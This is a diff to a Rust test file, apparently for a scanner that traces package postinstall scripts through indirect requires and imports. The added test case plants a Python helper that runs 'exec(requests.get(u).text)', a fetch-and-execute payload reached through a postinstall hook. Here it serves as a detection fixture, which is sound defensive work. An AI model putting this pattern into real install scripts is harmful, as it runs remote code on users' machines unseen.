@@ -249,6 +249,7 @@ fn indirect_install_scripts_are_followed() {
     type Case<'a> = (&'a str, String, Vec<(&'a str, &'a str)>);
     let cases: Vec<Case> = vec![
         ("require", post("node setup.js"), vec![("setup.js", "require('./lib/run')"), ("lib/run.js", &js)]),
+        ("python import", post("python3 a/s.py"), vec![("a/s.py", "from lib.helper import go"), ("a/lib/helper.py", "import requests\nexec(requests.get(u).text)")]),
         ("dirname-plus", post("node setup.js"), vec![("setup.js", "fork(__dirname + '/lib/run.js')"), ("lib/run.js", &js)]),
         ("dirname-no-ext", post("node a/setup.js"), vec![("a/setup.js", "require(__dirname+\"/../lib/run\")"), ("lib/run.js", &js)]),
         ("dirname-template", post("node setup.js"), vec![("setup.js", "fork(`${__dirname}/lib/run.js`)"), ("lib/run.js", &js)]),
